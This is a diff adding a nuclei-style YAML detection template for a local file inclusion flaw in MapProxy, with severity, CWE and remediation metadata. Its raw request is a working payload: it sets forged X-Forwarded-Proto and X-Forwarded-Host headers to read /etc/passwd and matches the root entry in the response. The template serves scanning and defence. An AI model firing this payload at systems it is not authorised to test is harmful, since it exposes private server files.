@@ -1,0 +1,49 @@
+id: mapproxy-file-read
+name: MapProxy - Local File Inclusion
+author: xbow,DhiyaneshDk
+severity: high
+description: MapProxy improperly validates and processes X-Forwarded headers, allowing attackers to construct file:// URLs that bypass access controls and read local files through local file inclusion vulnerability.
+tags:
+- mapproxy
+- oss
+- lfi
+- misconfig
+- vuln
+- nuclei
+references:
+- https://github.com/mapproxy/mapproxy
+- https://mapproxy.org
+info:
+  cwe-id: CWE-22
+  remediation: 'Update MapProxy to a patched version that properly validates X-Forwarded headers and restricts file:// URL schemes in proxy configurations.
+
+    '
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /{{path}}?wms_capabilities&type=external HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Forwarded-Proto: file
+
+    X-Forwarded-Host: ///etc/passwd#.xml
+
+
+    '
+  attack: batteringram
+  payloads:
+    path:
+    - ''
+    - demo
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    condition: and
+    regex:
+    - (?-ms:root:.*:0:0:)
+    - (?-ms:MapProxy)
+  - type: status
+    status:
+    - 200
